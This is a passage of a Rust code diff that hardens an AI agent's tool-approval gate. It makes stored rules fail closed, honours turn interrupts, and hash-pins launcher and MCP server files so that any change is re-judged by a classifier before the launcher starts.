@@ -4,6 +4,7 @@
 pub mod cascade;
 pub mod classifier;
 pub mod jev;
+pub mod pin;
 pub mod rules;
 
 use crate::events::{self, SystemEvent};
@@ -229,6 +230,8 @@ pub struct OwnedApproval {
     pub protected_paths: std::sync::Arc<ProtectedPaths>,
     pub judges: JudgeSource,
     pub transcript: Vec<ChatMessage>,
+    /// The calling turn's interrupt latch; a set latch blocks brokered actions.
+    pub interrupt: Option<tokio::sync::watch::Receiver<Option<crate::interrupt::InterruptCause>>>,
 }
 
 impl OwnedApproval {
@@ -248,6 +251,7 @@ impl OwnedApproval {
             protected_paths: std::sync::Arc::new(ctx.protected_paths.clone()),
             judges: ctx.judges.clone(),
             transcript: ctx.transcript.to_vec(),
+            interrupt: None,
         }
     }
 
@@ -295,7 +299,17 @@ pub async fn with_broker<F: std::future::Future>(gate: OwnedApproval, fut: F) ->
 /// integration) with the gate scoped around that tool.
 pub async fn decide_brokered(pool: &SqlitePool, tool: &str, args: &Value) -> Decision {
     match BROKER.try_with(std::sync::Arc::clone) {
-        Ok(gate) => decide(&gate.ctx(), tool, args).await,
+        Ok(gate) => {
+            let decision = decide(&gate.ctx(), tool, args).await;
+            let stopped = gate
+                .interrupt
+                .as_ref()
+                .is_some_and(|rx| rx.borrow().is_some());
+            if decision == Decision::Allow && stopped {
+                return fail_closed("the turn was interrupted before this action started");
+            }
+            decision
+        }
         Err(_) => unscoped_brokered(pool, NATIVE_HINT.load(Ordering::Relaxed)).await,
     }
 }
@@ -336,19 +350,20 @@ pub async fn effective_mode(pool: &SqlitePool, config: &crate::config::Config) -
     mode_for(pool, config.selfhost.native).await
 }
 
-/// Stored operator rules, else the defaults.
-pub async fn load_rules(pool: &SqlitePool) -> Rules {
-    match crate::db::get_setting(pool, RULES_KEY).await {
-        Ok(Some(raw)) => serde_json::from_str(&raw).unwrap_or_else(|e| {
-            tracing::warn!(error = %e, "stored tool approval rules unreadable; using defaults");
-            Rules::default()
-        }),
-        Ok(None) => Rules::default(),
-        Err(e) => {
-            tracing::warn!(error = %e, "tool approval rules read failed; using defaults");
-            Rules::default()
-        }
-    }
+/// Stored operator rules, the defaults only when none were ever saved; a
+/// failed read or corrupt/invalid stored value is an error, never defaults.
+pub async fn load_rules(pool: &SqlitePool) -> Result<Rules, String> {
+    let raw = match crate::db::get_setting(pool, RULES_KEY).await {
+        Ok(Some(raw)) => raw,
+        Ok(None) => return Ok(Rules::default()),
+        Err(e) => return Err(format!("tool approval rules could not be read ({e})")),
+    };
+    let rules: Rules = serde_json::from_str(&raw)
+        .map_err(|e| format!("stored tool approval rules are unreadable ({e})"))?;
+    rules
+        .validate()
+        .map_err(|e| format!("stored tool approval rules are invalid ({e})"))?;
+    Ok(rules)
 }
 
 /// Stored second layer, else the default (on, cheap tier).
@@ -378,20 +393,24 @@ pub fn validate_jev_allow_below(value: f64) -> Result<f64, String> {
     ))
 }
 
-/// Stored Jev allow cutoff, else [`cascade::ALLOW_BELOW`]; an unreadable or
-/// out-of-range value falls back to the default.
+/// Stored Jev allow cutoff, else [`cascade::ALLOW_BELOW`]; a failed read or
+/// corrupt/out-of-range value yields 0, so Jev alone never allows.
 pub async fn load_jev_allow_below(pool: &SqlitePool) -> f64 {
-    let stored = match crate::db::get_setting(pool, JEV_ALLOW_BELOW_KEY).await {
-        Ok(stored) => stored,
+    let raw = match crate::db::get_setting(pool, JEV_ALLOW_BELOW_KEY).await {
+        Ok(None) => return cascade::ALLOW_BELOW,
+        Ok(Some(raw)) => raw,
         Err(e) => {
-            tracing::warn!(error = %e, "approval Jev cutoff read failed; using default");
-            None
+            tracing::warn!(error = %e, "approval Jev cutoff read failed; Jev cannot allow");
+            return 0.0;
         }
     };
-    stored
-        .and_then(|raw| raw.parse::<f64>().ok())
-        .and_then(|v| validate_jev_allow_below(v).ok())
-        .unwrap_or(cascade::ALLOW_BELOW)
+    match raw.parse::<f64>().map(validate_jev_allow_below) {
+        Ok(Ok(value)) => value,
+        _ => {
+            tracing::warn!(%raw, "stored approval Jev cutoff invalid; Jev cannot allow");
+            0.0
+        }
+    }
 }
 
 /// Writes mode, rules and (when given) the second layer in one transaction.
@@ -854,28 +873,144 @@ pub async fn after_allow(ctx: &ApprovalCtx<'_>, tool: &str, args: &Value) {
         }
         "create_watcher" | "update_watcher" => {
             if let Some(command) = arg("poll_command") {
-                let base = roots(ctx).base;
-                approve_scripts(ctx.pool, command, base.as_deref()).await;
-                let mut dirs: Vec<PathBuf> = base.iter().cloned().collect();
-                dirs.extend(script_dirs(command, base.as_deref()));
-                pin_launch(ctx.pool, LaunchKind::Watcher, command, &dirs).await;
+                let roots = roots(ctx);
+                let base = roots.base.as_deref();
+                let mut dirs = launch_dirs(command, base);
+                for head in rules::command_heads(command) {
+                    if head.contains('/') {
+                        let path = base.map_or(PathBuf::from(head), |b| b.join(head));
+                        dirs.extend(launcher_dirs(&path, &roots));
+                    }
+                }
+                let kind = LaunchKind::Watcher;
+                pin_launch(ctx.pool, kind, ctx.agent_id, command, base, dirs, None).await;
             }
         }
         "create_mcp_integration" => {
             if let Some(key) = rules::command_text(tool, args) {
-                let dirs = script_dirs(&key, roots(ctx).base.as_deref());
-                pin_launch(ctx.pool, LaunchKind::Mcp, &key, &dirs).await;
+                let roots = roots(ctx);
+                let base = roots.base.as_deref();
+                let mut dirs = launch_dirs(&key, base);
+                let launcher = arg("command").and_then(pin::command_path);
+                if let Some(path) = &launcher {
+                    dirs.extend(launcher_dirs(path, &roots));
+                }
+                let identity = launcher.as_deref().and_then(pin::Launcher::of);
+                let kind = LaunchKind::Mcp;
+                pin_launch(ctx.pool, kind, ctx.agent_id, &key, base, dirs, identity).await;
             }
         }
         _ => {}
     }
 }
 
+/// A launcher's scope: its workspace (`base`), the script and load-path dirs
+/// its command names, and every `node_modules` above them.
+fn launch_dirs(command: &str, base: Option<&Path>) -> Vec<PathBuf> {
+    let mut dirs: Vec<PathBuf> = base.iter().map(|b| b.to_path_buf()).collect();
+    dirs.extend(script_dirs(command, base));
+    let deps = dependency_dirs(&dirs);
+    dirs.extend(deps);
+    dirs
+}
+
+/// Files above a scoped directory that tools resolve by walking upward.
+const TOOL_CONFIGS: &[&str] = &[
+    "Cargo.toml",
+    ".cargo/config.toml",
+    ".cargo/config",
+    "rust-toolchain",
+    "rust-toolchain.toml",
+    "go.work",
+    "go.mod",
+    "package.json",
+    "tsconfig.json",
+    "jsconfig.json",
+    "deno.json",
+    "deno.jsonc",
+    "bunfig.toml",
+    ".npmrc",
+    ".yarnrc.yml",
+    "pnpm-workspace.yaml",
+    ".babelrc",
+    "babel.config.js",
+    ".mocharc.json",
+    "jest.config.js",
+    "nodemon.json",
+    "pyproject.toml",
+    "setup.cfg",
+    "pip.conf",
+    ".python-version",
+    ".nvmrc",
+    ".node-version",
+    ".tool-versions",
+    ".envrc",
+];
+
+/// The command's script files plus every [`TOOL_CONFIGS`] path above `dirs`,
+/// present or not, so one appearing later is a change.
+fn launch_files(command: &str, base: Option<&Path>, dirs: &[PathBuf]) -> Vec<PathBuf> {
+    let mut files = rules::script_files(command, base);
+    for dir in dirs {
+        for ancestor in dir.ancestors().skip(1) {
+            files.extend(TOOL_CONFIGS.iter().map(|name| ancestor.join(name)));
+        }
+    }
+    files.sort();
+    files.dedup();
+    files
+}
+
+/// Workspace directories holding a launcher: its own, and for `bin`-style
+/// dirs (a venv, `node_modules/.bin`) the environment around it.
+fn launcher_dirs(path: &Path, roots: &rules::Roots<'_>) -> Vec<PathBuf> {
+    let mut dirs = Vec::new();
+    for candidate in [Some(path.to_path_buf()), std::fs::canonicalize(path).ok()]
+        .into_iter()
+        .flatten()
+    {
+        let Some(parent) = candidate.parent() else {
+            continue;
+        };
+        let inside = |dir: &Path| std::fs::canonicalize(dir).is_ok_and(|d| roots.contains(&d));
+        if !inside(parent) {
+            continue;
+        }
+        dirs.push(parent.to_path_buf());
+        let named = |n: &str| parent.file_name().is_some_and(|f| f == n);
+        if named("bin") || named(".bin") || named("Scripts") {
+            dirs.extend(
+                parent
+                    .parent()
+                    .filter(|env| inside(env))
+                    .map(Path::to_path_buf),
+            );
+        }
+    }
+    dirs
+}
+
+/// Every `node_modules` a script under `dirs` could resolve imports from.
+fn dependency_dirs(dirs: &[PathBuf]) -> Vec<PathBuf> {
+    let mut deps = Vec::new();
+    for dir in dirs {
+        for ancestor in dir.ancestors() {
+            if ancestor.file_name().is_some_and(|n| n == "node_modules") {
+                continue;
+            }
+            deps.push(ancestor.join("node_modules"));
+        }
+    }
+    deps
+}
+
 fn script_dirs(command: &str, base: Option<&Path>) -> Vec<PathBuf> {
-    rules::script_files(command, base)
+    let mut dirs: Vec<PathBuf> = rules::script_files(command, base)
         .iter()
         .filter_map(|file| file.parent().map(Path::to_path_buf))
-        .collect()
+        .collect();
+    dirs.extend(rules::load_dirs(command, base));
+    dirs
 }
 
 /// A long-lived launcher whose code is pinned at approval.
@@ -892,6 +1027,14 @@ impl LaunchKind {
             Self::Mcp => "mcp",
         }
     }
+
+    /// The decisions-log tool a re-judged start of this kind is recorded under.
+    pub fn drift_tool(self) -> &'static str {
+        match self {
+            Self::Watcher => "watcher_drift",
+            Self::Mcp => "mcp_drift",
+        }
+    }
 }
 
 /// Start of the current tick of the clock Linux stamps inode ctimes from; a
@@ -902,15 +1045,6 @@ fn pin_stamp_ns() -> i64 {
         return now;
     }
     chrono::Utc::now().timestamp_nanos_opt().unwrap_or(i64::MAX)
-}
-
-/// End of the current ctime tick, so writes already made this tick are absorbed.
-fn pin_tick_end_ns() -> i64 {
-    #[cfg(target_os = "linux")]
-    if let Some(tick) = coarse_clock(libc::clock_getres) {
-        return pin_stamp_ns().saturating_add(tick);
-    }
-    pin_stamp_ns()
 }
 
 #[cfg(target_os = "linux")]
@@ -926,18 +1060,90 @@ fn coarse_clock(
     ok.then(|| ts.tv_sec.saturating_mul(1_000_000_000) + ts.tv_nsec)
 }
 
-async fn pin_launch(pool: &SqlitePool, kind: LaunchKind, key: &str, dirs: &[PathBuf]) {
-    let mut dirs: Vec<String> = dirs.iter().map(|d| d.display().to_string()).collect();
+/// Records `bytes` as Saturn's own write to `path`, so a scope holding it
+/// leaves it out of its manifest while its content stays exactly this.
+pub async fn note_saturn_write(pool: &SqlitePool, path: &Path, bytes: &[u8]) {
+    use sha2::{Digest, Sha256};
+    let digest = hex::encode(Sha256::digest(bytes));
+    let now = chrono::Utc::now().timestamp();
+    let mut paths = vec![path.display().to_string()];
+    if let Ok(canonical) = std::fs::canonicalize(path) {
+        paths.push(canonical.display().to_string());
+    }
+    for path in paths {
+        let result = sqlx::query(
+            "INSERT OR REPLACE INTO approval_saturn_writes (path, sha256, written_at) \
+             VALUES (?, ?, ?)",
+        )
+        .bind(path)
+        .bind(&digest)
+        .bind(now)
+        .execute(pool)
+        .await;
+        if let Err(e) = result {
+            tracing::warn!(error = %e, "approval: saturn write not recorded");
+        }
+    }
+    let _ = sqlx::query(
+        "DELETE FROM approval_saturn_writes WHERE rowid NOT IN \
+         (SELECT rowid FROM approval_saturn_writes ORDER BY written_at DESC LIMIT ?)",
+    )
+    .bind(SATURN_WRITES_RETAINED)
+    .execute(pool)
+    .await;
+}
+
+const SATURN_WRITES_RETAINED: i64 = 5_000;
+
+async fn saturn_writes(pool: &SqlitePool) -> HashMap<String, String> {
+    sqlx::query_as::<_, (String, String)>("SELECT path, sha256 FROM approval_saturn_writes")
+        .fetch_all(pool)
+        .await
+        .unwrap_or_default()
+        .into_iter()
+        .collect()
+}
+
+async fn manifest_of(
+    pool: &SqlitePool,
+    dirs: Vec<PathBuf>,
+    files: Vec<PathBuf>,
+    previous: Option<pin::Manifest>,
+) -> pin::Manifest {
+    let saturn = saturn_writes(pool).await;
+    let stamp = pin_stamp_ns();
+    tokio::task::spawn_blocking(move || {
+        pin::build_attributed(&dirs, &files, previous.as_ref(), stamp, &saturn)
+    })
+    .await
+    .unwrap_or_else(|_| pin::Manifest::failed("the code walk did not finish"))
+}
+
+async fn pin_launch(
+    pool: &SqlitePool,
+    kind: LaunchKind,
+    owner: &str,
+    key: &str,
+    base: Option<&Path>,
+    mut dirs: Vec<PathBuf>,
+    launcher: Option<pin::Launcher>,
+) {
     dirs.sort();
     dirs.dedup();
+    let listed: Vec<String> = dirs.iter().map(|d| d.display().to_string()).collect();
+    let files = launch_files(key, base, &dirs);
+    let mut manifest = manifest_of(pool, dirs, files, None).await;
+    manifest.launcher = launcher;
     let result = sqlx::query(
-        "INSERT OR REPLACE INTO approval_launch_pins (kind, key, dirs, approved_at_ns) \
-         VALUES (?, ?, ?, ?)",
+        "INSERT OR REPLACE INTO approval_launcher_pins \
+         (kind, owner, key, dirs, approved_at_ns, manifest) VALUES (?, ?, ?, ?, ?, ?)",
     )
     .bind(kind.as_str())
+    .bind(owner)
     .bind(key)
-    .bind(serde_json::to_string(&dirs).unwrap_or_else(|_| "[]".into()))
+    .bind(serde_json::to_string(&listed).unwrap_or_else(|_| "[]".into()))
     .bind(pin_stamp_ns())
+    .bind(serde_json::to_string(&manifest).ok())
     .execute(pool)
     .await;
     if let Err(e) = result {
@@ -945,195 +1151,310 @@ async fn pin_launch(pool: &SqlitePool, kind: LaunchKind, key: &str, dirs: &[Path
     }
 }
 
-/// Moves a pin's approval time to now: files the launcher itself wrote while
-/// it ran (state files, caches) do not count as later edits.
-pub async fn refresh_launch_pin(pool: &SqlitePool, kind: LaunchKind, key: &str) {
-    let stamp = pin_tick_end_ns();
-    let result = sqlx::query(
-        "UPDATE approval_launch_pins SET approved_at_ns = ? WHERE kind = ? AND key = ?",
+/// One start of a pinned launcher, checked by [`launch_drift`].
+pub struct Launch<'a> {
+    pub pool: &'a SqlitePool,
+    /// Where a blocked re-judgment is announced, when there is a bus.
+    pub events: Option<&'a broadcast::Sender<SystemEvent>>,
+    pub native: bool,
+    pub kind: LaunchKind,
+    /// The agent that approved the launcher.
+    pub owner: &'a str,
+    pub key: &'a str,
+    pub base: Option<&'a Path>,
+    /// The command an MCP server spawns; its executable is part of the pin.
+    pub launcher: Option<&'a str>,
+    /// Judges for re-judgments; the process-wide ones when unset.
+    pub judges: Option<JudgeSource>,
+}
+
+/// Re-judgments one start may need before its scope holds still.
+const REJUDGES: usize = 3;
+
+/// In auto mode, checks a pinned launcher before it starts. A scope that
+/// changed since approval is re-judged with the changes as evidence; an allow
+/// re-pins exactly the judged manifest. `Err` says why it must not start (never
+/// approved, unpinnable, or blocked); `Ok` carries the approved executable's
+/// canonical path, which an MCP spawn must exec instead of re-resolving.
+pub async fn launch_drift(launch: &Launch<'_>) -> Result<Option<PathBuf>, String> {
+    if mode_for(launch.pool, launch.native).await == Mode::Off {
+        return Ok(None);
+    }
+    let pin: Result<Option<(String, Option<String>)>, _> = sqlx::query_as(
+        "SELECT dirs, manifest FROM approval_launcher_pins \
+         WHERE kind = ? AND owner = ? AND key = ?",
     )
-    .bind(stamp)
-    .bind(kind.as_str())
-    .bind(key)
-    .execute(pool)
+    .bind(launch.kind.as_str())
+    .bind(launch.owner)
+    .bind(launch.key)
+    .fetch_optional(launch.pool)
+    .await;
+    let (dirs, manifest) = match pin {
+        Ok(Some(pin)) => pin,
+        Ok(None) => return Err("it was never approved in auto mode".into()),
+        Err(e) => return Err(format!("its approval could not be read ({e})")),
+    };
+    let (Ok(dirs), Some(Ok(mut approved))) = (
+        serde_json::from_str::<Vec<String>>(&dirs),
+        manifest.map(|m| serde_json::from_str::<pin::Manifest>(&m)),
+    ) else {
+        return Err("its approval record is unreadable".into());
+    };
+    let mut dirs: Vec<PathBuf> = dirs.into_iter().map(PathBuf::from).collect();
+    dirs.extend(launch_dirs(launch.key, launch.base));
+    dirs.sort();
+    dirs.dedup();
+    let files = launch_files(launch.key, launch.base, &dirs);
+    for attempt in 0..=REJUDGES {
+        let previous = Some(approved.clone());
+        let mut now = manifest_of(launch.pool, dirs.clone(), files.clone(), previous).await;
+        if launch.kind == LaunchKind::Mcp {
+            now.launcher = launch
+                .launcher
+                .and_then(pin::command_path)
+                .as_deref()
+                .and_then(pin::Launcher::of);
+            if now.launcher.is_none() {
+                return Err("its command no longer resolves to an executable".into());
+            }
+        }
+        let changes = approved.changes(&now)?;
+        if changes.is_empty() && approved.launcher == now.launcher {
+            if approved.absorb_fingerprints(&now) {
+                store_manifest(launch, &approved).await;
+            }
+            return Ok(approved.launcher.map(|l| PathBuf::from(l.path)));
+        }
+        let what = approved
+            .drift(&now)
+            .unwrap_or_else(|| "its executable changed since auto mode approved it".into());
+        if attempt == REJUDGES {
+            return Err(format!(
+                "{what}, and its files kept changing while re-judged"
+            ));
+        }
+        let evidence = drift_subject(launch.kind, launch.key, &approved, &now, &changes);
+        if matches!(evidence, Evidence::Moved) {
+            continue;
+        }
+        if let Decision::Block { reason, .. } = rejudge(launch, evidence, &changes).await {
+            return Err(format!(
+                "{what}, and re-judging the change blocked it ({reason})"
+            ));
+        }
+        store_manifest(launch, &now).await;
+        approved = now;
+    }
+    unreachable!("the last attempt always returns")
+}
+
+async fn store_manifest(launch: &Launch<'_>, manifest: &pin::Manifest) {
+    let result = sqlx::query(
+        "UPDATE approval_launcher_pins SET manifest = ? WHERE kind = ? AND owner = ? AND key = ?",
+    )
+    .bind(serde_json::to_string(manifest).ok())
+    .bind(launch.kind.as_str())
+    .bind(launch.owner)
+    .bind(launch.key)
+    .execute(launch.pool)
     .await;
     if let Err(e) = result {
-        tracing::warn!(error = %e, "approval: launcher pin not refreshed");
-    }
-    // Edits after return must land in a later tick, or the stamp absorbs them.
-    for _ in 0..100 {
-        if pin_stamp_ns() >= stamp {
-            break;
-        }
-        tokio::time::sleep(std::time::Duration::from_millis(1)).await;
+        tracing::warn!(error = %e, "approval: launcher pin not updated");
     }
 }
 
-const WALK_ENTRIES: usize = 5_000;
-const WALK_TIME: std::time::Duration = std::time::Duration::from_secs(2);
-const WALK_SKIP: &[&str] = &[
-    ".git",
-    "node_modules",
-    "target",
-    ".venv",
-    "__pycache__",
-    ".watcher",
-];
-
-/// First non-directory entry under `dirs` changed at or after `since_ns`; a
-/// walk over its entry or time cap counts as changed.
-fn changed_since(dirs: &[PathBuf], since_ns: i64) -> Option<String> {
-    use std::os::unix::fs::MetadataExt as _;
-    let deadline = std::time::Instant::now() + WALK_TIME;
-    let mut seen = 0usize;
-    let mut visited = std::collections::HashSet::new();
-    let mut stack: Vec<PathBuf> = dirs.to_vec();
-    while let Some(dir) = stack.pop() {
-        if !visited.insert(dir.clone()) {
-            continue;
-        }
-        let Ok(entries) = std::fs::read_dir(&dir) else {
-            continue;
-        };
-        for entry in entries.flatten() {
-            seen += 1;
-            if seen > WALK_ENTRIES || std::time::Instant::now() > deadline {
-                return Some(format!("{} (too many files to verify)", dir.display()));
-            }
-            let path = entry.path();
-            let Ok(meta) = std::fs::symlink_metadata(&path) else {
-                continue;
+/// Judges a changed scope with the production cascade, as its owner's call.
+async fn rejudge(launch: &Launch<'_>, evidence: Evidence, changes: &pin::Changes) -> Decision {
+    let tool = launch.kind.drift_tool();
+    let judgment = match evidence {
+        Evidence::Subject(subject) => {
+            let role = match crate::db::get_agent(launch.pool, launch.owner).await {
+                Ok(Some(agent)) => agent.system_prompt.unwrap_or(agent.title),
+                _ => String::new(),
             };
-            if meta.is_dir() {
-                let name = entry.file_name();
-                if !WALK_SKIP.contains(&name.to_string_lossy().as_ref()) {
-                    stack.push(path);
-                }
-                continue;
-            }
-            let changed = meta.ctime().saturating_mul(1_000_000_000) + meta.ctime_nsec();
-            if changed >= since_ns {
-                return Some(path.display().to_string());
-            }
+            let authority = user_authored(launch.pool, launch.owner).await;
+            let prompt = classifier::build_prompt(
+                &role,
+                &authority.messages,
+                &authority.choices,
+                &[],
+                tool,
+                &subject,
+            );
+            let judges = launch.judges.clone().unwrap_or_else(launch_judges);
+            judge_with(launch.pool, &judges, prompt).await
         }
-    }
-    None
+        Evidence::TooLarge => cascade::Judgment {
+            decision: fail_closed(
+                "too many changes to judge at once; delete and re-create it to have it \
+                 approved again",
+            ),
+            stage: Some(Stage::Rule),
+            jev_p: None,
+        },
+        Evidence::Moved => unreachable!("moved evidence is rebuilt, never judged"),
+    };
+    let summary = format!(
+        "{} ({} added, {} modified, {} removed)",
+        crate::util::truncate(launch.key, 200),
+        changes.added.len(),
+        changes.modified.len(),
+        changes.removed.len()
+    );
+    record_decision(
+        launch.pool,
+        launch.events,
+        launch.owner,
+        tool,
+        &summary,
+        &judgment,
+    )
+    .await;
+    judgment.decision
 }
 
-/// In auto mode: why a pinned launcher must not start now (never approved,
-/// or a file in its directories changed since approval), if so.
-pub async fn launch_drift(
-    pool: &SqlitePool,
-    native: bool,
+/// What a changed scope can be judged on.
+#[derive(Debug)]
+enum Evidence {
+    Subject(String),
+    /// Every change, in full, does not fit the classifier's budget.
+    TooLarge,
+    /// A shown file no longer holds the bytes its manifest entry hashed.
+    Moved,
+}
+
+/// The command, every changed path in path order, and the full content of
+/// every changed text file, each verified against the digest `now` pinned;
+/// binaries are named as unseen code. Nothing is ever partially shown.
+fn drift_subject(
     kind: LaunchKind,
     key: &str,
-    base: Option<&Path>,
-) -> Option<String> {
-    if mode_for(pool, native).await == Mode::Off {
-        return None;
-    }
-    let pin: Result<Option<(String, i64)>, _> = sqlx::query_as(
-        "SELECT dirs, approved_at_ns FROM approval_launch_pins WHERE kind = ? AND key = ?",
-    )
-    .bind(kind.as_str())
-    .bind(key)
-    .fetch_optional(pool)
-    .await;
-    let (dirs, since) = match pin {
-        Ok(Some(pin)) => pin,
-        Ok(None) => return Some("it was never approved in auto mode".into()),
-        Err(e) => return Some(format!("its approval could not be read ({e})")),
-    };
-    let mut dirs: Vec<PathBuf> = serde_json::from_str::<Vec<String>>(&dirs)
-        .unwrap_or_default()
-        .into_iter()
-        .map(PathBuf::from)
-        .collect();
-    if kind == LaunchKind::Watcher {
-        dirs.extend(base.map(Path::to_path_buf));
-    }
-    dirs.extend(script_dirs(key, base));
-    match tokio::task::spawn_blocking(move || changed_since(&dirs, since)).await {
-        Ok(Some(path)) => Some(format!("{path} changed since auto mode approved it")),
-        Ok(None) => None,
-        Err(_) => Some("its files could not be verified".into()),
-    }
-}
-
-const SCRIPT_HASH_BYTES: u64 = 16 * 1024 * 1024;
-const SCRIPT_HASHES_RETAINED: i64 = 5_000;
-
-fn sha256_file(path: &Path) -> Option<String> {
+    approved: &pin::Manifest,
+    now: &pin::Manifest,
+    changes: &pin::Changes,
+) -> Evidence {
     use sha2::{Digest, Sha256};
-    if std::fs::metadata(path).ok()?.len() > SCRIPT_HASH_BYTES {
-        return None;
+    let budget = classifier::SUBJECT_CHARS;
+    let mut out = format!(
+        "{} start: files in its scope changed since auto mode approved it. Judge \
+         whether starting it with these changes is still what the user asked for.\n\
+         command: {}\n",
+        kind.as_str(),
+        cut(key, 2_000)
+    );
+    if approved.launcher != now.launcher {
+        let path = |l: &Option<pin::Launcher>| {
+            l.as_ref()
+                .map_or("(unidentified)".to_string(), |l| l.path.clone())
+        };
+        out.push_str(&format!(
+            "SCRIPT NOT SHOWN: executable was {}, now {} (replaced or retargeted)\n",
+            path(&approved.launcher),
+            path(&now.launcher)
+        ));
     }
-    Some(hex::encode(Sha256::digest(std::fs::read(path).ok()?)))
+    out.push_str(&format!(
+        "changes: {} added, {} modified, {} removed\n[changed paths]\n",
+        changes.added.len(),
+        changes.modified.len(),
+        changes.removed.len()
+    ));
+    let mut listed: Vec<(&str, char)> = Vec::new();
+    for (mark, paths) in [
+        ('+', &changes.added),
+        ('~', &changes.modified),
+        ('-', &changes.removed),
+    ] {
+        listed.extend(paths.iter().map(|p| (p.as_str(), mark)));
+    }
+    listed.sort();
+    for (path, mark) in &listed {
+        out.push_str(&format!("{mark} {path}\n"));
+    }
+    out.push_str("[changed file contents]\n");
+    for (path, mark) in listed.iter().filter(|(_, mark)| *mark != '-') {
+        let kind = if *mark == '+' { "added" } else { "modified" };
+        let Some(pinned) = now.content_digest(path) else {
+            return Evidence::Moved;
+        };
+        if std::fs::metadata(path).is_ok_and(|m| m.is_dir()) {
+            let target = std::fs::read_link(path).map(|t| t.display().to_string());
+            let target = target.unwrap_or_default();
+            out.push_str(&format!(
+                "--- {path} ({kind}): symlink to directory {target} ---\n"
+            ));
+            continue;
+        }
+        let room = budget.saturating_sub(out.len()) as u64;
+        match std::fs::metadata(path) {
+            Ok(meta) if meta.len() > room => return Evidence::TooLarge,
+            Ok(_) => {}
+            Err(_) => return Evidence::Moved,
+        }
+        let Ok(bytes) = std::fs::read(path) else {
+            return Evidence::Moved;
+        };
+        if hex::encode(Sha256::digest(&bytes)) != pinned {
+            return Evidence::Moved;
+        }
+        match String::from_utf8(bytes) {
+            Ok(text) if !text.contains('\0') => {
+                out.push_str(&format!("--- {path} ({kind}) ---\n{text}\n"));
+            }
+            Ok(text) => out.push_str(&unseen(path, kind, text.len())),
+            Err(e) => out.push_str(&unseen(path, kind, e.as_bytes().len())),
+        }
+        if out.len() > budget {
+            return Evidence::TooLarge;
+        }
+    }
+    match out.len() > budget {
+        true => Evidence::TooLarge,
+        false => Evidence::Subject(out),
+    }
 }
 
-async fn approve_scripts(pool: &SqlitePool, command: &str, base: Option<&Path>) {
-    let now = chrono::Utc::now().timestamp();
-    let result: Result<(), sqlx::Error> = async {
-        let mut tx = pool.begin().await?;
-        sqlx::query("DELETE FROM approval_script_hashes WHERE command = ?")
-            .bind(command)
-            .execute(&mut *tx)
-            .await?;
-        for path in rules::script_files(command, base) {
-            let Some(digest) = sha256_file(&path) else {
-                continue;
-            };
-            sqlx::query(
-                "INSERT OR REPLACE INTO approval_script_hashes \
-                 (command, path, sha256, approved_at) VALUES (?, ?, ?, ?)",
-            )
-            .bind(command)
-            .bind(path.to_string_lossy().as_ref())
-            .bind(digest)
-            .bind(now)
-            .execute(&mut *tx)
-            .await?;
-        }
-        sqlx::query(
-            "DELETE FROM approval_script_hashes WHERE rowid NOT IN \
-             (SELECT rowid FROM approval_script_hashes ORDER BY approved_at DESC LIMIT ?)",
-        )
-        .bind(SCRIPT_HASHES_RETAINED)
-        .execute(&mut *tx)
-        .await?;
-        tx.commit().await
-    }
-    .await;
-    if let Err(e) = result {
-        tracing::warn!(error = %e, "approval: watcher script digests not recorded");
-    }
+fn unseen(path: &str, kind: &str, bytes: usize) -> String {
+    format!("--- {path} ({kind}) ---\nSCRIPT NOT SHOWN: binary, {bytes} bytes\n")
 }
 
-/// For a watcher poll in auto mode: a script `command` runs that changed (or
-/// was never approved) since its command was last approved.
-pub async fn watcher_script_drift(
-    pool: &SqlitePool,
-    native: bool,
-    command: &str,
-    base: Option<&Path>,
-) -> Option<String> {
-    if mode_for(pool, native).await == Mode::Off {
-        return None;
+/// The longest prefix of `text` within `bytes`, on a char boundary.
+fn cut(text: &str, bytes: usize) -> &str {
+    let mut end = bytes.min(text.len());
+    while !text.is_char_boundary(end) {
+        end -= 1;
     }
-    for path in rules::script_files(command, base) {
-        let approved: Result<Option<String>, _> = sqlx::query_scalar(
-            "SELECT sha256 FROM approval_script_hashes WHERE command = ? AND path = ?",
-        )
-        .bind(command)
-        .bind(path.to_string_lossy().as_ref())
-        .fetch_optional(pool)
-        .await;
-        match approved {
-            Ok(Some(ref digest)) if sha256_file(&path).as_ref() == Some(digest) => {}
-            _ => return Some(path.display().to_string()),
-        }
+    &text[..end]
+}
+
+/// Builds the judges launch re-judgments use, read live.
+pub type JudgeFactory = std::sync::Arc<dyn Fn() -> JudgeSource + Send + Sync>;
+
+static LAUNCH_JUDGES: std::sync::RwLock<Option<JudgeFactory>> = std::sync::RwLock::new(None);
+
+tokio::task_local! {
+    static LAUNCH_JUDGES_SCOPE: JudgeSource;
+}
+
+/// Sets the judges launch re-judgments use; unset, they fail closed.
+pub fn set_launch_judges(factory: JudgeFactory) {
+    *LAUNCH_JUDGES.write().unwrap_or_else(|e| e.into_inner()) = Some(factory);
+}
+
+/// Runs `fut` with `judges` judging the launches it checks.
+pub async fn with_launch_judges<F: std::future::Future>(judges: JudgeSource, fut: F) -> F::Output {
+    LAUNCH_JUDGES_SCOPE.scope(judges, fut).await
+}
+
+fn launch_judges() -> JudgeSource {
+    if let Ok(scoped) = LAUNCH_JUDGES_SCOPE.try_with(Clone::clone) {
+        return scoped;
     }
-    None
+    let factory = LAUNCH_JUDGES
+        .read()
+        .unwrap_or_else(|e| e.into_inner())
+        .clone();
+    factory.map(|make| make()).unwrap_or_default()
 }
 
 /// What the static half settles, or the exact prompt the classifier judges.
@@ -1145,7 +1466,10 @@ pub enum Prepared {
 
 /// Rules, evidence and authority for one call, short of asking the model.
 pub async fn prepare(ctx: &ApprovalCtx<'_>, tool: &str, args: &Value) -> Prepared {
-    let rules = load_rules(ctx.pool).await;
+    let rules = match load_rules(ctx.pool).await {
+        Ok(rules) => rules,
+        Err(e) => return Prepared::Settled(fail_closed(e)),
+    };
     let roots = roots(ctx);
     let verdict = match http_target(ctx, tool).await {
         Some(target) => rules::evaluate_http_call(tool, args, &rules, &roots, &target),
@@ -1202,16 +1526,21 @@ pub async fn decide(ctx: &ApprovalCtx<'_>, tool: &str, args: &Value) -> Decision
 
 /// Jev and the second layer as configured; an off layer never calls an LLM.
 async fn judge(ctx: &ApprovalCtx<'_>, prompt: classifier::Prompt) -> cascade::Judgment {
-    let layer = load_second_layer(ctx.pool).await;
-    let llm = layer
-        .enabled
-        .then(|| ctx.judges.llm(&layer.model))
-        .flatten();
+    judge_with(ctx.pool, ctx.judges, prompt).await
+}
+
+async fn judge_with(
+    pool: &SqlitePool,
+    source: &JudgeSource,
+    prompt: classifier::Prompt,
+) -> cascade::Judgment {
+    let layer = load_second_layer(pool).await;
